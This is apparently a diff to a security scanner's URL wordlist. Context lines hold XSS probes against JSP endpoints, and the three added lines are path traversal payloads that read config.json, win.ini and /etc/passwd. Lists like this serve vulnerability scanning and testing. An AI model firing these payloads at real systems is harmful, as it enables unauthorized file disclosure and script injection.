@@ -955,3 +955,6 @@
 /{{randstr}}
 /o/marketplace-app-manager-web/icon.jsp?iconURL=https:///%22%3E%3Cimg%20src=x%20onerror=alert(document.domain)%3E
 /o/blogs-web/blogs/entry_cover_image_caption.jsp?coverImageURL=%22%3E%3Cscript%3Ealert(document.domain)%3C%2Fscript%3E
+/Electron/download/windows/..\..\..\Http\webroot\config.json
+/Electron/download/windows/\windows\win.ini
+/public/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e/etc/passwd
